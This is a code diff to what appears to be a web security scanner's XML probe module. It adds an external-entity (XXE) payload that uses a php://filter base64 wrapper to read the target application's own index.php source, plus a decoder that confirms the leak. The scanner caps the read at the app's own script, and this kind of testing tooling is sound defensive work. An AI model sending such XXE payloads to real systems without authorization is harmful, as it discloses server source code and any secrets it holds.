@@ -1,14 +1,18 @@
-"""Does an internal XML entity get expanded by the parser that reads the body?
+"""Does an XML entity get expanded by the parser that reads the body?
 
-Read-only and bounded. Two POSTs carry the same marker: one as plain text and
-one declared as an internal entity in a DOCTYPE. Only the entity form is a
-``candidate``, and only when the plain text does not come back — a route that
-echoes the request cannot show what the parser did. No external entity, no
-``file://`` or ``http://`` system identifier and no nested expansion is sent;
-file disclosure stays a dossier.
+Read-only and bounded. Three POSTs: a plain marker, the same marker as an
+internal entity, and — only when the internal entity expands — one external
+entity whose system identifier is `php://filter/convert.base64-encode` on the
+application's own script.  That last step proves a source read without touching
+`/etc/passwd`, `file://` or `http://`.  The plain request is the control: a
+route that echoes the body cannot be told apart from a parser, so it stays
+inconclusive.
 """
 from __future__ import annotations
 
+import base64
+import binascii
+import re
 import uuid
 
 from app.capabilities.base import Context, READ_ONLY, Result, fill, text
@@ -19,6 +23,7 @@ MODE = "probe"
 INTENT = READ_ONLY
 
 _HINTS = (r"xml|soap|import|feed|upload|parse",)
+_BLOB = re.compile(r"[A-Za-z0-9+/]{20,}={0,2}")
 
 
 def _body(canary: str, entity: bool) -> bytes:
@@ -29,6 +34,27 @@ def _body(canary: str, entity: bool) -> bytes:
             "<r><v>&c;</v></r>").encode()
     return ('<?xml version="1.0" encoding="UTF-8"?>'
             f"<r><v>{canary}</v></r>").encode()
+
+
+def _wrapper_body(script: str) -> bytes:
+    """The PAT `XXE PHP Wrapper` shape, limited to the app's own script."""
+    return (
+        '<?xml version="1.0" encoding="UTF-8"?>'
+        f'<!DOCTYPE r [<!ENTITY x SYSTEM "php://filter/convert.base64-encode/'
+        f'resource={script}">]>'
+        "<r><v>&x;</v></r>").encode()
+
+
+def _php_blob(body: str) -> str:
+    for match in _BLOB.finditer(body):
+        blob = match.group(0)
+        try:
+            raw = base64.b64decode(blob + "=" * (-len(blob) % 4))
+        except (ValueError, binascii.Error):
+            continue
+        if raw[:80].lstrip().startswith((b"<?php", b"<?=")):
+            return blob[:24] + "…"
+    return ""
 
 
 def run(ctx: Context) -> list[Result]:
@@ -81,11 +107,25 @@ def run(ctx: Context) -> list[Result]:
             evidence + "; the route echoes the request, so expansion cannot "
             "be told apart from reflection", url=url)]
 
+    wrapper = ctx.send("POST", url, headers=headers, intent=INTENT,
+                       body=_wrapper_body("index.php"))
+    blob = _php_blob(text(wrapper))
+    evidence += (f"; wrapper={wrapper.get('status')}"
+                 f"/{'php-source' if blob else 'no-blob'}")
+    if blob:
+        return [Result(
+            NAME, CATEGORY, "confirmed",
+            "An external entity read the application's own source",
+            evidence + f"; the php://filter entity returned a base64 blob that "
+            f"decodes to a PHP source header ({blob}); no other path was read",
+            url=url, status=int(wrapper.get("status") or 0),
+            raw={"route": fill(route, "") or route, "signal": "php-wrapper"})]
+
     return [Result(
         NAME, CATEGORY, "candidate",
         "An internal XML entity was expanded",
         evidence + "; the marker appears only when it is declared as an "
-        "entity, and no external identifier was sent", url=url,
+        "entity, and the wrapper read returned no source blob", url=url,
         status=int(entity.get("status") or 0),
         raw={"route": fill(route, "") or route, "signal": "internal-entity"})]
 
